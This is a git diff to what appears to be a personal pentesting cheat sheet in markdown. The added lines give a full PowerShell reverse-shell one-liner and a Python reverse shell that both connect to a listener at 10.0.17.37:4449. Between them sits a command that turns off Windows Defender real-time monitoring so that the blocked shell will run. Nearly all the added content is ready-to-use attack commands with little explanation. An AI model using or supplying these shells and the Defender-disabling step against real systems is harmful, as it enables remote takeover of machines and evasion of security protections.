@@ -77,6 +77,34 @@ The `-G` flag sends it as a GET request and `--data-urlencode` handles all the s
 <img width="488" height="96" alt="image" src="https://github.com/user-attachments/assets/ec665f2f-414f-4449-860a-8ada701f39f3" />
 
 
-## Windows Powershell Reverse Shell
+## Windows Powershell Reverse Shell in cmd
+
+```bash
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.37',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
+
+This will fail to start
 
 
+
+### Disable Windows Defender 
+
+```bash
+Set-MpPreference -DisableRealtimeMonitoring $true
+```
+
+### Run this again now 
+
+```bash
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.37',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
+
+<img width="497" height="259" alt="image" src="https://github.com/user-attachments/assets/851d9a2a-fa09-495c-82c4-0a90aaaef6a3" />
+
+
+## Python reverse shell
+
+```bash
+python3 -c 'import
+socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.37",4449));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call(["/bin/bash","-i"])'
+```
